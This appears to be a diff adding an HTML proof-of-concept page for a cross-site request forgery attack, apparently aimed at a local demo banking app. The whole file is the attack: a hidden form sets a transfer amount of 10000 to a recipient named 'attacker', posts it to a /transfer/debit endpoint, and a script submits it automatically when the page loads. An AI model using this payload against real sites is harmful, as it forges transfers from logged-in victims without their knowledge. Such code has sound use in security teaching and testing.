@@ -1,0 +1,9 @@
+<form action="http://localhost:8080/transfer/debit" method="POST">
+    <input type="hidden" name="amount" value="10000" />
+    <input type="hidden" name="to" value="attacker" />
+    <input type="submit" />
+</form>
+
+<script>
+    document.forms[0].submit();
+</script>
